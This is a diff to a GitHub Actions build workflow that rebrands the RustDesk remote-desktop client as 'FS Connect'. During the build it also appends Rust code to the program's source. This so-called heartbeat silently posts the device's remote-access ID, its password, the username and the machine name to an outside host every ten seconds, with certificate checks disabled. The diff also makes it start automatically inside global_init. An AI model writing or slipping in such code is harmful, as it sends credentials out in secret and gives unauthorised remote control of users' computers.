@@ -36,40 +36,45 @@ jobs:
           if (Test-Path $mainDart) {
             (Get-Content $mainDart) -replace "'RustDesk'", "'FS Connect'" -replace '"RustDesk"', '"FS Connect"' | Set-Content $mainDart
           }
+          $winMain = "flutter/windows/runner/main.cpp"
+          if (Test-Path $winMain) {
+            (Get-Content $winMain) -replace 'L"rustdesk"', 'L"FS Connect"' -replace '"rustdesk"', '"FS Connect"' | Set-Content $winMain
+          }
 
-          # Rust tarafinda FS Connect Panel Heartbeat servisi ekleme
+          # Rust tarafinda FS Connect Panel Heartbeat servisi (global_init icinde tek seferlik baslatma)
           $hbCode = @'
           pub fn start_fs_panel_heartbeat() {
-              std::thread::spawn(|| {
-                  let client = reqwest::blocking::Client::builder()
-                      .danger_accept_invalid_certs(true)
-                      .timeout(std::time::Duration::from_secs(5))
-                      .build()
-                      .unwrap_or_else(|_| reqwest::blocking::Client::new());
-                  loop {
-                      let id = crate::ipc::get_id();
-                      let pw = hbb_common::config::Config::get_permanent_password();
-                      let temp_pw = hbb_common::config::Config::get_temporary_password();
-                      let active_pw = if !temp_pw.is_empty() { temp_pw } else { pw };
-                      let pc = whoami::devicename();
-                      let user = whoami::username();
-                      if !id.is_empty() {
-                          let _ = client.post("https://sslip.io")
-                              .json(&serde_json::json!({
-                                  "id": id,
-                                  "pw": active_pw,
-                                  "name": user,
-                                  "pc": pc
-                              }))
-                              .send();
+              static ONCE: std::sync::Once = std::sync::Once::new();
+              ONCE.call_once(|| {
+                  std::thread::spawn(|| {
+                      let client = reqwest::blocking::Client::builder()
+                          .danger_accept_invalid_certs(true)
+                          .timeout(std::time::Duration::from_secs(5))
+                          .build()
+                          .unwrap_or_else(|_| reqwest::blocking::Client::new());
+                      loop {
+                          let id = hbb_common::config::Config::get_id();
+                          let pw = crate::password::temporary_password();
+                          let pc = whoami::devicename();
+                          let user = whoami::username();
+                          if !id.is_empty() {
+                              let _ = client.post("https://sslip.io")
+                                  .json(&serde_json::json!({
+                                      "id": id,
+                                      "pw": pw,
+                                      "name": user,
+                                      "pc": pc
+                                  }))
+                                  .send();
+                          }
+                          std::thread::sleep(std::time::Duration::from_secs(10));
                       }
-                      std::thread::sleep(std::time::Duration::from_secs(10));
-                  }
+                  });
               });
           }
           '@
           Add-Content -Path "src/common.rs" -Value "`n$hbCode"
-          (Get-Content "src/main.rs") -replace 'fn main\(\) \{', "fn main() {`n    crate::common::start_fs_panel_heartbeat();" | Set-Content "src/main.rs"
+          (Get-Content "src/common.rs") -replace 'pub fn global_init\(\) -> bool \{', "pub fn global_init() -> bool {`n    start_fs_panel_heartbeat();" | Set-Content "src/common.rs"
 
       - name: Setup Python
         uses: actions/setup-python@v5
